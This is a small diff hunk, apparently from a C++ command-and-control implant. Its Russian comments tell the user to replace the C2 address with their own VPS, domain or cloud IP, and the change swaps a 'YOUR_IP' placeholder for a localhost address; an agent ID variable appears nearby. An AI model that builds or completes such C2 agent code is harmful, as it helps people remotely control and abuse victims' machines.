@@ -24,7 +24,7 @@
 
 // ═══════════ КОНФИГ ═══════════
 // ЗАМЕНИ на свой C2 (VPS / домен / Reg.облако IP)
-static const wchar_t* C2 = L"http://ТВОЙ_IP:8080";
+static const wchar_t* C2 = L"http://127.0.0.1:8080";
 // ══════════════════════════════
 
 static std::wstring g_agentId;
